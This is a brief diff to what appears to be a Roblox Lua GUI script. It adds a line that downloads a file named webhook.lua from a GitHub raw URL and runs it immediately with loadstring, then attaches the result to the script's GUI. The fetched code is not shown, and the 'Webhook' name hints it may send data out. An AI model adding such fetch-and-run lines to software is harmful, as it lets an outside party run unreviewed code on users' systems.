@@ -259,6 +259,8 @@ task.spawn(function()
 	end
 end)
 
+local Webhook = loadstring(game:HttpGet("https://raw.githubusercontent.com/Viozxy/HyperCode.by_Viozxy/refs/heads/main/webhook.lua?v=" .. os.time()))()
+notify = Webhook(gui, rushBtn)
 task.spawn(function()
 	while gui.Parent do
 		task.wait(5)
